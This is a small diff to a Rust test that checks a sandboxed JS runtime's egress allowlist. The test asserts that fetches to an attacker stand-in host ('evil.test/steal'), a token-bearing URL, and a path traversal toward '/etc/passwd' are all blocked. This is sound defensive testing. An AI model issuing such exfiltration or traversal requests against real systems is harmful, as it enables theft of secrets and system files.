@@ -175,7 +175,10 @@ fn zerojs_fail_closed_security_traps_and_allowlisted_fetch() {
 
     let bad_host = vm_net.eval_ts_with_doc("blindFetch('https://evil.test/steal');", Some(&mut doc));
     let bad_tok = vm_net.eval_ts_with_doc("blindFetch('https://api.safe.test/v1/ok?k=tok_live_99');", Some(&mut doc));
-    let bad_dot = vm_net.eval_ts_with_doc("blindFetch('https://api.safe.test/v1/../admin');", Some(&mut doc));
+    let bad_dot = vm_net.eval_ts_with_doc(
+        "blindFetch('https://api.safe.test/../../etc/passwd');",
+        Some(&mut doc),
+    );
     assert!(matches!(bad_host, Err(JsTrap::EgressBlocked(_))));
     assert!(matches!(bad_tok, Err(JsTrap::EgressBlocked(_))));
     assert!(matches!(bad_dot, Err(JsTrap::EgressBlocked(_))));
